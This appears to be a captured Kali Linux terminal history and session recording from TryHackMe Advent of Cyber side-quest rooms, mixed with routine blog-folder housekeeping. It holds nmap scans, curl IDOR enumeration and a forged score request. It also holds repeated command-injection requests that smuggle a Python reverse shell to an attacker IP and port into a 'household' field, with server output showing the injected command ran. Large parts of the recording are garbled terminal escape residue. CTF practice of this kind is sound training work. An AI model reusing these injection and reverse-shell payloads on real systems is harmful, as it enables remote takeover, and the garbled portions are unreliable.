+  852  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n  -b "session=eyJ3b24iOnRydWV9.axXyLw.ArvcZZISDu9j_VJ33dxgy6FRwqc" \\n  -H "Content-Type: application/x-www-form-urlencoded" \\n  --data-urlencode 'household=creekside_inn;python3 -c '\''import socket,subprocess,os;s=socket.socket();s.connect(("192.168.162.134",8888));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])'\'''
+  853  echo "### Pivot: Testing note capture" >> index.qmd
+  854  echo "Found flag THM{REDACTED} on host [REDACTED_IP]"\n
+  855  cd /home/kali/sf_posts
+  856  ls
+  857  vim ~/.zshrc
+  858  newroom aoc-sq4 base-camp 
+  859  newroom aoc-sq3 "test title"
+  860  ls
+  861  cd ..
+  862  ls
+  863  apropos marktext
+  864  sudo apt search marktext
+  865  nvim
+  866  cat ~/.config/nvim/init.lua
+  867  nvin
+  868  nvim
+  869  touch  ~/.config/nvim/init.lua
+  870  whereis neovin
+  871  whereis neovim
+  872  whereis nvim
+  873  cd ~/.config
+  874  ls
+  875  mkdir nvim
+  876  touch  ~/.config/nvim/init.lua
+  877  nvim  ~/.config/nvim/init.lua
+  878  cd /home/kali/sf_posts
+  879  ls
+  880  nvim notes.md
+  881  ls
+  882  ls current/images
+  883  rm current/images/*
+  884  ls current/images
+  885  nvim ~/.zshrc
+  886  newroom test-room sample-check "Test Room: Pipeline Check"\n
+  887  cleanlog
+  888  nvim ~/.zshrc
+  889  which newroom
+  890  source ~/.zshrc
+  891  which newroom
+  892  rm -rf /home/kali/sf_posts/current\n
+  893  cd ..
+  894  cd ~
+  895  newroom test-room sample-check "Test Room: Pipeline Check"\n
+  896  cd ..
+  897  ls
+  898  rm -rf aoc-sq{3,4}
+  899  ls
+  900  rm -rf 2026-12-07-aoc-sq5-up-the-mountain
+  901  rm -rf aoc-sq2
+  902  newroom aoc-sq2 box-office "AoC Side Quest #2: Box Office"
+  903  ls
+  904  cd ..
+  905  ls
+  906  rm -rf test-room
+  907  ls
+  908  cd ..
+  909  ls
+  910  source ~/.zshrc
+  911  newroom aoc-sq5 up-the-mountain
+  912  echo "### Pivot: Testing note capture" >> index.qmd\n
+  913  echo "Found flag THM{REDACTED} on host [REDACTED_IP]"\n
+  914  nvim ~/.zshrc
+  915  newroom test-room sample-check "Test Room: Pipeline Check"\n
+  916  cleanlog
+  917  cd ..
+  918  ls
+  919  rm -rf 2026-12-07-test-room-sample-check
+  920  cat _metadata.yml
+  921  rm test-capture.png
+  922  rm -rf 2026-12-07-aoc-sq2-box-office
+  923  ls
+  924  nmap -sC -sV -p 0-65535 [REDACTED_IP]
+  925  curl -i -X GET http://[REDACTED_IP]/account.php?user_id={1-55}
+  926  curl -i -X GET http://[REDACTED_IP]/account.php?user_id={1-55} \\n-b "PHPSESSID=pu712v5b2op2jum3qtej1ooemv"
+  927  curl -i -X GET "http://[REDACTED_IP]/account.php?user_id=[1-55]" \\n-b "PHPSESSID=pu712v5b2op2jum3qtej1ooemv"
+  928  curl -i -X GET 'http://[REDACTED_IP]/account.php?user_id=[1-55]' \\n-b "PHPSESSID=pu712v5b2op2jum3qtej1ooemv"
+  929  curl -i -X GET http://[REDACTED_IP]/account.php?user_id=[1-55] \\n-b "PHPSESSID=pu712v5b2op2jum3qtej1ooemv"
+  930  curl -i -X GET http://[REDACTED_IP]/account.php?user_id='[1-55]' \\n-b "PHPSESSID=pu712v5b2op2jum3qtej1ooemv"
+  931  curl -i -X GET http://[REDACTED_IP]/account.php?user_id=1 \\n-b "PHPSESSID=pu712v5b2op2jum3qtej1ooemv" | grep -i THM
+  932  curl -i -X GET http://[REDACTED_IP]/account.php?user_id=1 \\n-b "PHPSESSID=pu712v5b2op2jum3qtej1ooemv"
+  933  sudo apt update && sudo apt upgrade -y
+  934  sudo apt install falkon
+  935  falkon --disable-gpu --no-sandbox
+  936  cd vm_shared
+  937  sudo openvpn '/home/kali/vm_shared/us-east-1-ksngstr-regular.ovpn'
+  938  ping [REDACTED_IP]
+  939  cd htb
+  940  cd ../htb
+  941  cd ../thn
+  942  cd ../thm
+  943  ls
+  944  nvim race_conditions.py
+  945  python3 race_conditions.py
+  946  cd ~
+  947  cd vm_shared
+  948  sudo openvpn '/home/kali/vm_shared/us-east-1-ksngstr-regular.ovpn'
+  949  firefox --safe-mode
+  950  firefox
+  951  firefox --safe-mode
+  952  firefox
+  953  falkon --disable-gpu
+  954  firefox
+  955  history
+  956  curl -i -X POST http://[REDACTED_IP]:31337/api/score \\n-H "Content-Type: application\json" \\n-d '{"score": 100, "sig": "ec8425c96f613570d7bdc5c513c6e579ee707a187adaf7826c33f237dbebccc9"\n}' 
+                                                                                 ]0;kali@kali: ~/sf_posts/2026-12-08-aoc-sq1-unwinnable-game
+┌──(kali㉿kali)-[~/sf_posts/2026-12-08-aoc-sq1-unwinnable-game]
+└─$ [?1h=[?2004h!!!8!8!8551[?1l>[?2004l
+                                                                                 ]0;kali@kali: ~/sf_posts/2026-12-08-aoc-sq1-unwinnable-game
+┌──(kali㉿kali)-[~/sf_posts/2026-12-08-aoc-sq1-unwinnable-game]
+└─$ curl -i -X POST http://[REDACTED_IP]:31337/api/recover \
+  -b "session=eyJ3b24iOnRydWV9.axXyLw.ArvcZZISDu9j_VJ33dxgy6FRwqc" \
+  -H "Content-Type: application/x-www-form-urlencoded" \
+  --data-urlencode 'household=creekside_inn;python3 -c '\''import socket,subprocess,os;s=socket.socket();s.connect(("YOUR_VPN_IP",4444));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])'\'''[?1h=[?2004hcurl -i -X-b "session=eyJ3b24iOnRydWV9.axXyLw.ArvcZZISDu9j_VJ33dxgy6FRwqc"-H "Content-Type: application/x-www-form-urlencoded"--data-urlencode 'household=creekside_inn;python3 -c ''import socket,subprocess,os;s=socket.socket();s.connect(("YOUR_VPN_IP",4444));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])''''yJ3b24iOnRydWV9.ax9mTQ.LPdB6igVgAbd8mFY3rPhil2QCqA'yJ3b24iOnRydWV9.ax9mTQ.LPdB6igVgAbd8mFY3rPhil2QCqA                       d                         ' '  ''''''" \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ " \ yJ3b24iOnRydWV9.ax9mTQ.LPdB6igVgAbd8mFY3rPhil2QCqA" \             /:31337/api/recover \[REDACTED_IP]:31337/api/recover \(or r   f fd 8));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])'\'''8));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])'\'''8));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])'\'''8));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])'\'''(or r   f fd d   i in n   ( (0 0, 1",8));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])'\'''9",8));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])'\'''2",8));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])'\'''/",8));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])'\'''1",8));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])'\'''6",8));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])'\'''8",8));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])'\'''.",8));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])'\'''1",8));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])'\'''6",8));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])'\'''2",8));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])'\'''.",8));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])'\'''1",8));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])'\'''3",8));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])'\'''4",8));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])'\'''[?1l>[?2004lHTTP/1.1 200 OK
+Server: Werkzeug/3.1.9 Python/3.12.3
+Date: Mon, 14 Dec 2026 04:25:34 GMT
+Content-Type: application/json
+Content-Length: 278
+Vary: Cookie
+Connection: close
+
+{"output":"Command '/opt/cypher-stream/recover.sh creekside_inn;python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"192/168.162.134\",8888));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call([\"/bin/sh\",\"-i\"])'' returned non-zero exit status 1."}
+                                                                                 ]0;kali@kali: ~/sf_posts/2026-12-08-aoc-sq1-unwinnable-game
+┌──(kali㉿kali)-[~/sf_posts/2026-12-08-aoc-sq1-unwinnable-game]
+└─$ [?1h=[?2004hcurl -i -X POST http://[REDACTED_IP]:31337/api/recover \
+  -b "session=eyJ3b24iOnRydWV9.ax9mTQ.LPdB6igVgAbd8mFY3rPhil2QCqA" \
+  -H "Content-Type: application/x-www-form-urlencoded" \
+  --data-urlencode 'household=creekside_inn;python3 -c '\''import socket,subprocess,os;s=socket.socket();s.connect(("192/168.162.134",8888));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])'\'''curl -i -X-b "session=eyJ3b24iOnRydWV9.ax9mTQ.LPdB6igVgAbd8mFY3rPhil2QCqA"-H "Content-Type: application/x-www-form-urlencoded"--data-urlencode 'household=creekside_inn;python3 -c ''import socket,subprocess,os;s=socket.socket();s.connect(("192/168.162.134",8888));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])'''d) .168.162.134",8));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])'\'''[?1l>[?2004l
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.9 Python/3.12.3
+Date: Mon, 14 Dec 2026 04:28:48 GMT
+Content-Type: application/json
+Content-Length: 272
+Vary: Cookie
+Connection: close
+
+{"output":"Command '/opt/cypher-stream/recover.sh creekside_inn;python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"192.168.162.134\",8888));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call([\"/bin/sh\",\"-i\"])'' timed out after 10 seconds"}
+                                                                                 ]0;kali@kali: ~/sf_posts/2026-12-08-aoc-sq1-unwinnable-game
+┌──(kali㉿kali)-[~/sf_posts/2026-12-08-aoc-sq1-unwinnable-game]
+└─$ [?1h=[?2004h[?2004l
+
+Script done on 2026-12-14 00:45:09-05:00 [COMMAND_EXIT_CODE="0"]
